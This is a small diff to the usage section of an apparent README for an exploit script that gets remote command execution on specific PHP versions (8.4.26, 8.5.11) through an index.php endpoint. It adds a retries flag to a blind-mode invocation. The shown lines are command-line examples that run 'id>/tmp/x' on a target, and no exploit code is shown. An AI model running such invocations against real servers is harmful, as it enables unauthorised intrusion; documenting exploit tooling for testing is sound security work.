@@ -59,7 +59,7 @@ becomes usable. Only **8.4.26** and **8.5.11** on x86_64 are verified end-to-end
 python3 exploit.py -u http://127.0.0.1:8085/index.php --container <docker-name> -c 'id>/tmp/x'
 
 # explicit version, blind (no proof read-back)
-python3 exploit.py -u http://target/index.php --version 8.5.11 -c 'id>/tmp/x'
+python3 exploit.py -u http://target/index.php --version 8.5.11 -c 'id>/tmp/x' --retries 9
 
 # show the profile + offset inventory
 python3 exploit.py --list
